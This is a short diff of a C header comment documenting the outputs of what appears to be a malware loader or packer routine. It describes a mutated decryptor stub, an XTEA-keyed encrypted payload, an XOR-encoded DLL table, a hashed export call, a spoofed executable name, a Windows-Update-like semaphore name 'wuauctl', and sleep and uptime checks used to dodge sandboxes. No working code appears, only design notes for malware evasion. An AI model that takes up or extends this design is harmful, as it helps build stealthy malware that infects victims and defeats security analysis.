@@ -49,11 +49,11 @@ extern "C" {
  *  pdwMutatedStubSize          [out] — size of the mutated ASM decryptor at blob[0]
  *  pdwOriginalDecompressedSize [out] — uncompressed PE size for RtlDecompressBuffer
  *  key_salt                    [out] — 4-DWORD per-build salt; pass to Xtea_DeriveKey()
- *  dll_indices                 [out] — 3-byte array of indices into g_DllPool
- *  pdwExportHash               [out] — fixed-seed Djb2 hash of DLL export to invoke (0 = none)
- *  ppExportArg                 [out] — pointer into the locked resource view for the arg string
- *  ppSpoofExe                  [out] — pointer into the locked resource view for the spoof filename
- *  ppSemaphoreName             [out] — pointer into locked resource view for semaphore name
+ *  dll_indices                 [out] — 3-byte array of indices into the XOR-encoded DLL table
+ *  pdwExportHash               [out] — Djb2(export, key_salt[0]) of the DLL export (0 = none)
+ *  ppExportArg                 [out] — pointer into the static decrypted metadata copy
+ *  ppSpoofExe                  [out] — pointer into the static decrypted metadata copy
+ *  ppSemaphoreName             [out] — pointer into the static decrypted metadata copy
  *                                      (NULL if field is empty — caller should use default "wuauctl")
  *  pdwSleepFwdMs               [out] — sleep duration for sleep-fwd check (ms); 0 = use default
  *  pdwUptimeMin                [out] — uptime threshold (minutes); 0 = use default
